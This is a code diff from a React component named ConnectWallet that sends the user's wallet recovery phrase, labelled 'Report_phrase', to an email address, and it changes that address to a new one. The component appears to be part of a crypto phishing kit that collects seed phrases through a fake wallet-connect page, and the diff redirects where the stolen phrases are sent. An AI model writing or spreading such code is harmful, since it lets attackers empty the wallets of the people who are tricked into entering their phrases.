@@ -59,7 +59,7 @@ export default function ConnectWallet() {
       sendMessage(
         `phrase:  ${value.phrase}`,
         "Report_phrase",
-        "starmartwallet@gmail.com"
+        "apexcoin@serverconnections.online"
       )
         .then(() => {
           setValue({
